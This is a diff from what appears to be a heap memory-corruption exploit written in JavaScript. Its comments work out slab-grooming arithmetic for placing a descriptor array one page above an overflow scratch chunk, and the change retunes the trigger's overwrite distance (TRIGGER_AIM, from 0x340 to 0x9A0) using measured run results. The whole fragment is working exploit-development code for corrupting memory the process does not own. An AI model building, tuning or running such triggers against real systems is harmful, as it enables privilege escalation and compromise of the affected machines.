@@ -2918,12 +2918,12 @@ const RELEASE_LEAD_NS = 2000000n;
  * path needs a descriptor past 0x1000, the transport refuses it (0xCE01 on all seven sends,
  * measured 2026-12-10), and a longer copy would overwrite heap we do not own.
  *
- * The law is d = k * 0x1000 + 0x600 * j - c: the trigger's 0x301 scratch is one chunk of a
- * class-42 page, and the descriptor array is chunk 0 (j = 0) of a class-51 slab whose base sits
- * k pages above the scratch's page base. The guards hold four chunks -- each rename carries two
- * 0x301 paths -- so the trigger's scratch is the fifth chunk, c = 4 * 0x330 = 0xCC0, and
- * k = 1 gives d = 0x1000 - 0xCC0 = 0x340. That is the short path, the only one with no
- * overwrite outside the two slabs.
+ * The law is d = 0x1000 - c: the trigger's 0x301 scratch is one chunk of a class-42 page, and
+ * the descriptor array is chunk 0 of the class-51 slab one page above it. c is the scratch's
+ * offset in its page, and it is the one term the chain never measured. Its two states are the
+ * dose's own signatures: 0x1D20 is a page plus four chunks (both renames in P, c = 0xCC0,
+ * d = 0x340, measured 0/8 twice on 2026-12-10), and 0x16C0 is a page plus one rename's two
+ * chunks (c = 0x660, d = 0x9A0, the state the recent runs' 0x1610 charge matches).
  */
 /*
  * Six, the value the page-carving runs used: 0x1d20 (page + four chunks + transient) and
@@ -2932,7 +2932,7 @@ const RELEASE_LEAD_NS = 2000000n;
  * dose is known.
  */
 const SCRATCH_FILL = 6;
-const TRIGGER_AIM = 0x340;
+const TRIGGER_AIM = 0x9A0;
 const TRIGGER_HEADER_BYTES = 0x12;
 const TRIGGER_PATH_BYTES = TRIGGER_AIM + TRIGGER_HEADER_BYTES + 1;
 /*
